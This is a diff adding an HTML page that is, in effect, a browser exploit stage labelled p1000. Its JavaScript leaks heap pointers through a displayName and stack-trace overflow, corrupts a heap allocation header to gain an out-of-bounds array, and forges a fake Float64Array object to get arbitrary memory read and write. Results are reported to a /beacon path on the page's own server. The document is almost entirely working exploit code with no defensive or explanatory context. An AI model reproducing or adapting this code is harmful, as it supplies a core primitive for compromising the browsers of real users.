@@ -1,0 +1,324 @@
+<!--
+  p1000 (ARW complete, from p960/p957...) = p957 (masked PreciseAllocation header -> ARRAY-HIT; C[50] block found
+  above bfOOB; RAWJS) + FAKE Float64Array -> arbitrary read/write:
+    stage 8: after R8 create MK, 80 M-slices C[i], ta=new Float64Array(4)
+    stage 9: cellM; lattice scan for C block (slot0&slot100==cellM) -> idxC;
+             OOB[idxC+7]=bits(P) -> cidx (C[cidx][7]===victim)
+    stage 10-13: addrof(ta) -> cellTA; read cellTA(+0,+16,+32):
+             w0 (hdr: structureID/type 0x2f), m_vector raw, m_length=4,
+             m_byteOffset=0, m_mode=0x10 (FastTypedArray)
+    stage 13: find a KEEP double block above bfOOB (slots == 1.1) -> storage;
+             build fake cell at fakeAddr = keepBf + 800 (OOB raw writes):
+               +0 w0, +8 0, +16 m_vector, +24 0x100000, +32 0, +40 0x10
+             inject OOB[idxC+7] = bits(fakeAddr) -> F = C[cidx][7]
+             (no GC / no BigInt inside the stretch):
+               F[0]===bits(cellM)  (raw read of victim[0] at B)
+               F[0]=bits(P)        -> victim[0]===victim (raw write to B)
+               OOB[fIdx+2]=bits(bfOOB) -> F[0]===1.1 (retarget m_vector)
+               F[0]=bits(0x1122334455667788) -> readback + OOB[0] changed
+             restore OOB[0]=1.1, OOB[idxC+7]=bits(cellM), F=null
+             emit results, churn -> GCOK.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p1000 repaired overflow -> ARW</title>
+<style>body{background:#111;color:#ccc;font:13px/1.7 monospace;padding:12px}
+pre{color:#0f0;background:#000;padding:8px;white-space:pre-wrap}</style></head>
+<body>p1000: repaired PreciseAllocation header + IndexingHeader overflow -> OOB -> ARW checks
+<pre id="log"></pre>
+<script>
+(function(){
+var L=document.getElementById('log');
+function emit(t,m){ var s=t+(m!==undefined?' '+m:''); L.textContent+=s+'\n';
+  try{var x=new XMLHttpRequest();x.open('GET','/beacon/P1000-'+encodeURIComponent(s),false);x.send();}catch(e){} }
+window.onerror=function(m){emit('ERR',String(m).slice(0,140));};
+function q(name,def){ var m=new RegExp('[?&]'+name+'=([^&]*)').exec(location.search||''); return m?decodeURIComponent(m[1]):def; }
+function hex(s){ var out=''; for(var i=0;i<s.length;i++){ var c=s.charCodeAt(i)&0xff; out+=(c<16?'0':'')+c.toString(16); } return out; }
+function u32le(v){ return [v&255,(v>>>8)&255,(v>>>16)&255,(v>>>24)&255]; }
+function leHexToBig(h){ var out='0x'; for(var i=h.length-2;i>=0;i-=2) out+=h.substr(i,2); return BigInt(out); }
+function u64leBig(p){ var a=[]; for(var i=0;i<8;i++){ a.push(Number((p>>BigInt(8*i))&255n)); } return a; }
+function mkPrefix(len, ptrBig){ return String.fromCharCode.apply(null, u32le(1).concat(u32le(len>>>0)).concat(u64leBig(ptrBig))); }
+function hx(v){ return '0x'+v.toString(16); }
+var LO=BigInt('0x1000000000'), HI=BigInt('0x1008000000');
+function ptrLike(v){ return v>=LO && v<HI && (v&7n)===0n; }
+function q0(h){ return leHexToBig(h.slice(0,16)); }
+function q1(h){ return leHexToBig(h.slice(16,32)); }
+var BUF=new ArrayBuffer(8), F64=new Float64Array(BUF), U32=new Uint32Array(BUF);
+function bitsToDouble(b){ U32[0]=Number(b & 0xFFFFFFFFn); U32[1]=Number((b>>32n)&0xFFFFFFFFn); return F64[0]; }
+function doubleToBits(d){ F64[0]=d; return BigInt(U32[0]) + (BigInt(U32[1])<<32n); }
+function bitsHex(b){ var s=b.toString(16); while(s.length<16) s='0'+s; return s; }
+
+var N=parseInt(q('n','196608'),10)||196608;
+var MAXITER=parseInt(q('maxiter','12000'),10)||12000;
+var G=parseInt(q('g','220'),10);
+var AL=parseInt(q('al','25000'),10)||25000;
+var WAVES=parseInt(q('waves','24'),10);
+var ROUNDS=parseInt(q('rounds','2'),10)||0;
+var ANCHOR=parseInt(q('anchor','98304'),10)||0;
+var SCRUB=parseInt(q('scrub','64'),10)||0;
+var JITTER=parseInt(q('jitter','393216'),10)||0;
+var DELTA=parseInt(q('delta','4188'),10)||4188;
+var K=parseInt(q('keep','200'),10)||0;
+var CHURN=parseInt(q('churn','10'),10)||0;
+var M=N-16;
+
+var prefix=mkPrefix(0,0n);
+emit('START','p1000-v1 maxiter='+MAXITER+' delta='+DELTA+' keep='+K+' churn='+CHURN+' M='+M);
+try{ Error.stackTraceLimit=2; }catch(e){ emit('LIMIT-ERR',String(e).slice(0,80)); }
+
+var HAS_TD=(typeof TextDecoder==='function');
+var PAY=new Uint8Array(M);
+for(var pi=0; pi<M; pi++) PAY[pi]=0x45;   /* 'E' fill; first byte has bit2 set */
+window.__P1000_PAY=PAY;
+var DEC=null;
+try{ if(HAS_TD) DEC=new TextDecoder('latin1'); }catch(e){ HAS_TD=false; }
+window.__P1000_DEC=DEC;
+
+var victim=new Array(8);
+for(var vi=0;vi<8;vi++) victim[vi]={v:vi};
+window.__P1000_VICTIM=victim;
+window.__P1000_FLAT='F'.repeat(64);
+
+window.__P1000_KEEP=[];
+try{
+  if(K>0){
+    var srcK=new Array(AL); srcK.fill(1.1);   /* ArrayWithDouble slices */
+    for(var ki=0; ki<K; ki++) window.__P1000_KEEP.push(srcK.slice(0, AL));
+    srcK=null;
+    emit('KEEP','n='+window.__P1000_KEEP.length+' al='+AL+' t0='+(typeof window.__P1000_KEEP[0][0]));
+  }
+}catch(e){ emit('KEEP-ERR',String(e).slice(0,80)); }
+
+if(ANCHOR>0){ try{ window.__P1000_ANCHOR='A'.repeat(ANCHOR); }catch(e){} }
+if(ROUNDS>0 && G>0){
+  for(var r=0; r<ROUNDS; r++){
+    var keep=[];
+    var src=new Array(AL); src.fill(victim);
+    for(var gi=0; gi<G; gi++) keep.push(src.slice(0, AL));
+    src=null; keep=null;
+    for(var w=0; w<WAVES; w++){ var junk=[]; for(var j=0;j<20000;j++) junk.push({a:j,b:victim}); junk=null; }
+    emit('GROOM-ROUND','r='+(r+1)+'/'+ROUNDS);
+  }
+}
+
+window.__P1000_PREFIX=prefix;
+var makeOuterE=null, makeOuterD=null, makeOuter=null;
+try{
+  var srcE='return function () { arguments.callee.displayName = window.__P1000_PREFIX + "E".repeat('+(N-16)+'); return (function () { arguments.callee.displayName = window.__P1000_FLAT; return new Error(); })(); };';
+  var srcD='return function () { arguments.callee.displayName = window.__P1000_PREFIX + window.__P1000_DEC.decode(window.__P1000_PAY); return (function () { arguments.callee.displayName = window.__P1000_FLAT; return new Error(); })(); };';
+  makeOuterE=new Function(srcE);
+  if(HAS_TD) makeOuterD=new Function(srcD);
+  makeOuter=makeOuterE;
+}catch(e){ emit('FN-ERR',String(e).slice(0,120)); return; }
+function scrub(n, v){ if (n<=0) return v; return scrub(n-1, v+1); }
+function setTarget(t){ target=t; prefix=mkPrefix(16,t); window.__P1000_PREFIX=prefix; }
+
+var stage=1, target=0n, P=0n, B=0n, cellK=0n, bfK=0n, hdrBase=0n, qidx=0, hdrHex='';
+var MK=null, C=[], ta=null, cellM=0n, cellC0=0n, bfC0=0n, idxC=-1, cidxG=-1, cellTA=0n, w0TA=0n, mlTA=0n, mdTA=0n;
+var OOB=null, cellOOB=0n, bfOOB=0n, armedHits=0, freed=0, hitIdxG=-1;
+var iter, outer, err, s, normal, val, lastAt, nameStart;
+for(iter=0; iter<MAXITER; iter++){
+  outer=null; err=null; s='';
+  try{
+    outer=makeOuter();
+    err=outer();
+    if(SCRUB>0) scrub(SCRUB, 1);
+    if(JITTER>0){ var jr=(Math.imul(iter+1, 2654435761)>>>0)%JITTER; window.__P1000_JUNK='j'.repeat(jr); }
+    s=err.stack||'';
+  }catch(e){ emit('ITER-ERR','iter='+iter+' '+String(e).slice(0,100)); break; }
+  normal=(s.indexOf(prefix)!==-1);
+  if(normal){ if((iter%20)===0) emit('PROGRESS','iter='+iter+' stage='+stage); continue; }
+
+  lastAt=s.lastIndexOf('@'); nameStart=lastAt-N;
+  var h16=hex(s.slice(Math.max(0,lastAt-16),lastAt));
+  val=hex(s.slice(nameStart, nameStart+16));
+
+  if(stage===1){
+    var p=leHexToBig(h16.slice(8,24));
+    emit('HIT1','iter='+iter+' w16='+h16+' p='+hx(p));
+    if(!ptrLike(p)){ emit('BAD-P',hx(p)); break; }
+    P=p;
+    var KEEP=window.__P1000_KEEP;
+    freed=0;
+    for(var fi=1; fi<KEEP.length; fi+=2){ if(KEEP[fi]!==null){ KEEP[fi]=null; freed++; } }
+    emit('FREED','n='+freed+' kept='+(KEEP.length-freed));
+    stage=2; setTarget(P); emit('STEP','2 read P'); continue;
+  }
+  if(stage===2){
+    var hv=q0(val); B=q1(val) & ~7n;
+    emit('R2','hdr='+hx(hv)+' B='+hx(B));
+    if(!ptrLike(B)){ emit('BAD-B',hx(B)); break; }
+    victim[0]=window.__P1000_KEEP[0];
+    stage=3; setTarget(B); emit('STEP','3 read B (slot0=KEEP[0])'); continue;
+  }
+  if(stage===3){
+    cellK=q0(val);
+    emit('R3','cellK='+hx(cellK)+' s1='+hx(q1(val)));
+    if(!ptrLike(cellK)){ emit('BAD-K',hx(cellK)); break; }
+    stage=4; setTarget(cellK); emit('STEP','4 read KEEP[0] cell'); continue;
+  }
+  if(stage===4){
+    bfK=q1(val) & ~7n;
+    emit('R4','bfK='+hx(bfK)+' hdrBase='+hx(bfK-0x70n));
+    if(!ptrLike(bfK)){ emit('BAD-BFK',hx(bfK)); break; }
+    hdrBase=bfK-0x70n; qidx=0; hdrHex='';
+    stage=5; setTarget(hdrBase); emit('STEP','5 read PA header[0]'); continue;
+  }
+  if(stage===5){
+    emit('HDR','q='+qidx+' at='+hx(target)+' hex='+val);
+    hdrHex+=val; qidx++;
+    if(qidx<7){ setTarget(hdrBase + BigInt(qidx*16)); emit('STEP','5 read PA header['+qidx+']'); continue; }
+    /* build payload: 104-byte PA header template at fiber[196480..], then 0x57*8 IndexingHeader */
+    var hb=[];
+    for(var bi=0; bi<104; bi++) hb.push(parseInt(hdrHex.substr(bi*2,2),16));
+    /* mask template: keep only 0x10..0x1F (cellSize, flags/marked, attributes, lowerTier);
+       zero list node (0x00..0x0F) and subspace/WeakSet (0x20..0x67). This also guarantees
+       no payload byte lies in 0x80..0x9F (TextDecoder('latin1') is windows-1252 and would
+       upconvert the fiber to 16-bit). */
+    for(var zi=0; zi<16; zi++) hb[zi]=0;
+    for(var zj=32; zj<104; zj++) hb[zj]=0;
+    var base=M-8-104;  /* 196480 */
+    for(var bj=0; bj<104; bj++) PAY[base+bj]=hb[bj];
+    for(var bk=0; bk<8; bk++) PAY[M-8+bk]=0x57;
+    emit('PAYSET','base='+base+' hdr0..15='+hdrHex.slice(0,32)+' idxHdrOrig='+hdrHex.slice(208,224));
+    if(!(HAS_TD && makeOuterD)){ emit('NODEC','no TextDecoder'); break; }
+    makeOuter=makeOuterD;
+    prefix=mkPrefix(16+DELTA, P); window.__P1000_PREFIX=prefix;
+    stage=6; emit('ARMED','len='+(16+DELTA)+' delta='+DELTA+' ptr=P fiber=TD-hdr'); continue;
+  }
+  if(stage===6){
+    armedHits++;
+    var hits=0, hitIdx=-1, KK=window.__P1000_KEEP;
+    for(var ii=0; ii<KK.length; ii++){
+      var arr=KK[ii];
+      if(arr===null) continue;
+      var ln=-1; try{ ln=arr.length; }catch(e){ ln=-2; }
+      if(ln!==AL){ hits++; hitIdx=ii; emit('ARRAY-HIT','idx='+ii+' len='+ln+' hex='+(ln>=0?hx(ln):'neg')); }
+    }
+    emit('KEEPSCAN','hit#'+armedHits+' iter='+iter+' hits='+hits);
+    if(hits>0){
+      OOB=KK[hitIdx]; window.__P1000_OOB=OOB; hitIdxG=hitIdx;
+      emit('HITB','iter='+iter+' idx='+hitIdx+' B='+hx(B));
+      victim[0]=OOB;
+      makeOuter=makeOuterE;
+      stage=7; setTarget(B); emit('STEP','7 read B (slot0=OOB)'); continue;
+    }
+    continue;
+  }
+  if(stage===7){
+    cellOOB=q0(val);
+    emit('R7','cellOOB='+hx(cellOOB)+' slot1='+hx(q1(val)));
+    if(!ptrLike(cellOOB)){ emit('BAD-R7',hx(cellOOB)); break; }
+    stage=8; setTarget(cellOOB); emit('STEP','8 read OOB cell'); continue;
+  }
+  if(stage===8){
+    var chdr=q0(val); bfOOB=q1(val) & ~7n;
+    emit('R8','hdr='+hx(chdr)+' type=0x'+(Number((chdr>>32n)&0xffn)).toString(16)+' bf='+hx(bfOOB));
+    if(!ptrLike(bfOOB)){ emit('BAD-R8',hx(bfOOB)); break; }
+
+    MK={m:1}; window.__P1000_M=MK;
+    var srcC=new Array(AL); srcC.fill(MK);
+    C=[]; for(var ci=0; ci<80; ci++) C.push(srcC.slice(0, AL));
+    srcC=null; window.__P1000_C=C;
+    ta=new Float64Array(4); ta[0]=1.5; ta[1]=2.5; window.__P1000_TA=ta;
+    emit('MADE','C='+C.length+' al='+AL+' ta='+ta.length);
+    victim[0]=MK;
+    stage=9; setTarget(B); emit('STEP','9 read B (slot0=MK)'); continue;
+  }
+  if(stage===9){
+    cellM=q0(val); emit('M','cellM='+hx(cellM)+' s1='+hx(q1(val)));
+    if(!ptrLike(cellM)){ emit('BAD-M',hx(cellM)); break; }
+    function bh(dv){ if(typeof dv!=='number'||dv!==dv) return 'X'; return bitsHex(doubleToBits(dv)); }
+    var foundK=-1, foundIdx=-1, cidx=-1;
+    var maxK=199-hitIdxG; if(maxK>150) maxK=150; if(maxK<1) maxK=1;
+    var dCellM0=bitsToDouble(cellM);
+    for(var k=1; k<=maxK; k++){
+      var ix=k*0x6200;
+      var dv=OOB[ix];
+      if(typeof dv==='number' && dv===dv && doubleToBits(dv)===cellM){
+        var dv2=OOB[ix+100];
+        if(typeof dv2==='number' && dv2===dv2 && doubleToBits(dv2)===cellM){
+          OOB[ix+7]=bitsToDouble(P);
+          var ci=-1;
+          for(var q2=0; q2<C.length; q2++){ if(C[q2][7]===victim){ ci=q2; break; } }
+          if(ci>=0){ foundK=k; foundIdx=ix; cidx=ci; break; }
+          OOB[ix+7]=dCellM0;
+          emit('CAND-NO','k='+k);
+        }
+      }
+    }
+    if(foundK<0){ emit('NOFOUND','no C block above bfOOB'); emit('DONE','p1000-nofound'); return; }
+    idxC=foundIdx; bfC0=bfOOB + BigInt(foundK)*0x31000n;
+    emit('FOUND','k='+foundK+' bfC='+hx(bfC0)+' idxC='+idxC+' cidx='+cidx);
+    emit('RAWJS','cidx='+cidx+' C[ci][7]===victim? '+(cidx>=0));
+    cidxG=cidx;
+    victim[0]=ta;
+    stage=10; setTarget(B); emit('STEP','10 read B (slot0=ta)'); continue;
+  }
+  if(stage===10){
+    cellTA=q0(val); emit('TA0','cellTA='+hx(cellTA)+' s1='+hx(q1(val)));
+    if(!ptrLike(cellTA)){ emit('BAD-TA0',hx(cellTA)); break; }
+    stage=11; setTarget(cellTA); emit('STEP','11 read ta cell +0'); continue;
+  }
+  if(stage===11){
+    w0TA=q0(val); emit('TA1','+0='+val);
+    stage=12; setTarget(cellTA+16n); emit('STEP','12 read ta cell +16'); continue;
+  }
+  if(stage===12){
+    mlTA=q1(val); emit('TA2','+16='+val);
+    stage=13; setTarget(cellTA+32n); emit('STEP','13 read ta cell +32'); continue;
+  }
+  if(stage===13){
+    mdTA=q1(val); emit('TA3','+32='+val+' w0='+hx(w0TA)+' mlen='+hx(mlTA)+' mode='+hx(mdTA));
+    if(!ptrLike(w0TA) && w0TA===0n){ emit('BAD-TA',hx(w0TA)); break; }
+    /* find a KEEP double block above bfOOB: slots all 1.1 */
+    var keepK=-1;
+    for(var k2=1; k2<=maxK; k2++){
+      var ix2=k2*0x6200;
+      if(OOB[ix2]===1.1 && OOB[ix2+5]===1.1 && OOB[ix2+AL-1]===1.1){ keepK=k2; break; }
+    }
+    if(keepK<0){ emit('NOKEEP','no 1.1 block above bfOOB'); emit('DONE','p1000-nokeep'); return; }
+    var keepBf=bfOOB + BigInt(keepK)*0x31000n;
+    var fakeIdx=keepK*0x6200 + 100;                 /* slot 100 of that KEEP block */
+    var fakeAddr=keepBf + 800n;                     /* keepBf + 100*8 */
+    emit('FAKEPOS','keepK='+keepK+' keepBf='+hx(keepBf)+' fakeIdx='+fakeIdx+' fakeAddr='+hx(fakeAddr));
+    /* build fake Float64Array cell (6 words) via OOB raw writes */
+    OOB[fakeIdx+0]=bitsToDouble(w0TA);              /* hdr (structureID + type 0x2f ...) */
+    OOB[fakeIdx+1]=bitsToDouble(0n);                /* m_butterfly = 0 */
+    OOB[fakeIdx+2]=bitsToDouble(B);                 /* m_vector = B (victim butterfly) */
+    OOB[fakeIdx+3]=bitsToDouble(0x100000n);         /* m_length = 1M */
+    OOB[fakeIdx+4]=bitsToDouble(0n);                /* m_byteOffset = 0 */
+    OOB[fakeIdx+5]=bitsToDouble(mdTA);              /* m_mode = 0x10 FastTypedArray */
+    emit('FAKEBUILT','at='+hx(fakeAddr));
+    /* precompute doubles (BigInt allowed here) */
+    var dP=bitsToDouble(P), dCellM=bitsToDouble(cellM), dB=bitsToDouble(B), dbf=bitsToDouble(bfOOB), dW=bitsToDouble(0x1122334455667788n), dFake=bitsToDouble(fakeAddr);
+    /* ---- critical stretch: injection -> use -> restore. no BigInt/alloc/emit ---- */
+    OOB[idxC+7]=dFake;                              /* fake pointer into C[cidx][7] */
+    var F=C[cidxG][7];
+    var r0=F[0]; var okRead=(r0===dCellM);
+    F[0]=dP; var okWrite=(victim[0]===victim);
+    OOB[fakeIdx+2]=dbf; var r1=F[0]; var okRead2=(r1===1.1);
+    F[0]=dW; var r2=F[0]; var okWrite2=(r2===dW); var okOob=(OOB[0]!==1.1);
+    OOB[0]=1.1;
+    OOB[idxC+7]=dCellM;                             /* restore C slot to MK */
+    F=null;
+    /* ---- end critical stretch ---- */
+    emit('ARWREAD','F[0]==bits(cellM)? '+okRead);
+    emit('ARWWRITE','F[0]=bits(P) -> victim[0]===victim? '+okWrite);
+    emit('ARWRETARGET','m_vector=bfOOB -> F[0]===1.1? '+okRead2);
+    emit('ARWRAW','persist? '+(C[cidxG][7]===MK));
+    emit('ARWW2','F[0]=bits(0x1122..) readback? '+okWrite2+' OOB[0] changed? '+okOob);
+    if(CHURN>0){
+      for(var c=0; c<CHURN; c++){
+        var tmp=[]; for(var j=0; j<20000; j++) tmp.push({a:j,b:j}); tmp=null;
+        if(((c+1)%10)===0) emit('CHURN','c='+(c+1));
+      }
+      emit('GCOK','survived churn='+CHURN);
+    }
+    emit('DONE','p1000-complete');
+    return;
+  }
+}
+emit('NOHIT','iter='+iter+' stage='+stage+' armedHits='+armedHits);
+emit('DONE','p1000-nohit');
+})();
+</script>
+</body></html>
